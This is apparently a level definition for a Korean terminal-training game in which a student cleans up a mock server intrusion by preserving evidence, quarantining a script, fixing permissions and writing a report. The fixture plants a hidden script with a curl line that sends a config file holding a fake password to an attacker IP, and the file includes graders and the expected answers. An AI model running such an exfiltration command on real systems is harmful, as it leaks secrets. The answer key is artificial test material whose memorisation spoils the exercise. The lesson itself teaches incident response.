@@ -1,0 +1,129 @@
+name: HOODINAL
+title: 침입 흔적이 남은 서버 혼자 정리하기
+order: 100
+placement: true
+minutes: 15
+briefing: |
+  후훗, 새벽에 누가 /srv/site를 들쑤시고 갔다. 뒤처리는 네 몫이다.
+  증거는 ~/evidence에 챙기고, 놈이 열어 둔 건 닫고, 놈의 쓰레기는 치워라.
+  힌트는 없다. 증거나 사이트 파일을 날리면 거기서 끝. 다 됐다 싶으면 확인을 눌러라.
+user: student
+cwd: /home/student
+groups:
+  - { name: student, gid: 1000 }
+users:
+  - { name: student, uid: 1000, gid: 1000 }
+files:
+  - { path: /home/student, dir: true }
+  - { path: /srv, dir: true, owner: root }
+  - { path: /srv/site, dir: true }
+  - path: /srv/site/index.html
+    mode: "666"
+    content: |
+      <h1>마왕성 안내</h1>
+  - path: /srv/site/menu.txt
+    mode: "666"
+    content: |
+      오늘의 메뉴: 영혼 수프
+  - path: /srv/site/style.css
+    content: |
+      h1 { color: crimson; }
+  - path: /srv/site/config.env
+    content: |
+      DB_PASSWORD=FAKE-hood-1234
+  - { path: /srv/site/logs, dir: true }
+  - path: /srv/site/logs/access.log
+    content: &log |
+      02:58 203.0.113.9 GET /index.html 200
+      03:01 198.51.100.7 GET /menu.txt 200
+      03:04 203.0.113.66 GET /index.html 200
+      03:05 203.0.113.66 GET /config.env 200
+      03:07 203.0.113.9 GET /style.css 200
+      03:09 203.0.113.66 POST /uploads/.sync.sh 201
+      03:10 203.0.113.66 GET /uploads/.sync.sh 200
+      03:12 198.51.100.7 GET /index.html 200
+      03:14 203.0.113.66 POST /index.html 200
+  - { path: /srv/site/uploads, dir: true }
+  - path: /srv/site/uploads/photo-list.txt
+    content: |
+      vacation-01.jpg
+  - path: /srv/site/uploads/.sync.sh
+    mode: "777"
+    content: &script |
+      # 가짜 침입 스크립트(실행되지 않음)
+      curl http://203.0.113.66/collect --data-binary @/srv/site/config.env
+  - { path: /tmp, dir: true, owner: root, mode: "777" }
+  - { path: /tmp/.x11-cache, dir: true }
+  - path: /tmp/.x11-cache/scan.out
+    content: |
+      port 22 open
+  - path: /tmp/.x11-cache/words.txt
+    content: |
+      123456
+# 지금 내용이 어느 파일에도 남지 않으면 되돌릴 수 없다: 바로 게임오버.
+keep:
+  - /srv/site/logs/access.log
+  - /srv/site/uploads/.sync.sh
+  - /srv/site/uploads/photo-list.txt
+  - /srv/site/index.html
+  - /srv/site/menu.txt
+  - /srv/site/style.css
+  - /srv/site/config.env
+goals:
+  - id: backup-log
+    text: 접속 기록 /srv/site/logs/access.log의 사본을 ~/evidence에 남기기(원본은 그대로)
+    check:
+      type: all
+      checks:
+        - { type: file_text, path: /home/student/evidence/access.log, equals: *log }
+        - { type: file_exists, path: /srv/site/logs/access.log }
+  - id: seize-script
+    text: 침입자가 심은 스크립트를 찾아 ~/evidence로 옮기기
+    check:
+      type: all
+      checks:
+        - { type: file_text, path: /home/student/evidence/.sync.sh, equals: *script }
+        - { type: missing, path: /srv/site/uploads/.sync.sh }
+  - id: disarm-script
+    text: 압수한 스크립트는 주인만 읽고 쓰게 하기
+    check: { type: mode, path: /home/student/evidence/.sync.sh, mode: "600" }
+  - id: report
+    text: ~/evidence/report.txt에 침입자 IP(첫 줄)와 그 IP의 접속 기록 줄 수(둘째 줄) 적기
+    check:
+      type: file_text
+      path: /home/student/evidence/report.txt
+      equals: |
+        203.0.113.66
+        5
+  - id: close-open-files
+    text: /srv/site에서 누구나 고칠 수 있게 열린 파일을 모두 644로 되돌리기
+    check:
+      type: all
+      checks:
+        - { type: mode, path: /srv/site/index.html, mode: "644" }
+        - { type: mode, path: /srv/site/menu.txt, mode: "644" }
+        - { type: mode, path: /srv/site/style.css, mode: "644" }
+  - id: lock-config
+    text: 비밀번호가 든 설정 파일은 주인만 읽고 쓰게 잠그기
+    check: { type: mode, path: /srv/site/config.env, mode: "600" }
+  - id: remove-tmp
+    text: 침입자가 /tmp에 남긴 작업 폴더를 통째로 지우기
+    check: { type: missing, path: /tmp/.x11-cache }
+fail_lines:
+  - "후훗, 놈이 네 뒷정리를 보고 다시 놀러 오겠다더군."
+  - "서버에 침입자 냄새가 진동한다. 청소한 거 맞나?"
+  - "증거 수첩이 텅 비었군. 법정에서 뭐라 할 텐가, 애송이."
+  - "열린 문을 그대로 두고 퇴근이라. 대범하구나."
+  - "HOODINAL이 하품한다. 터미널부터 다시 배워 올 텐가?"
+success:
+  line: "…말도 안 돼. HOODINAL을 혼자서? 후, 오늘만 인정해 주지."
+  explain:
+    - "`cp`로 원본을 둔 채 증거를 남기고, `mv`와 `chmod 600`으로 스크립트를 격리했다."
+    - "`grep IP | wc -l`로 센 결과를 `>>`로 덧붙여 보고서를 만들었다."
+    - "`ls -l`과 `ls -a`로 열린 권한과 숨은 흔적을 찾아 닫고 치웠다."
+cards:
+  - id: terminal-recap
+    title: 침입 뒤 정리 순서
+    body: |
+      증거 보존 `cp` · 격리 `mv`, `chmod 600` · 추적 `grep | wc -l` · 청소 `rm -r`.
+      지우기 전에 보존이 먼저다.
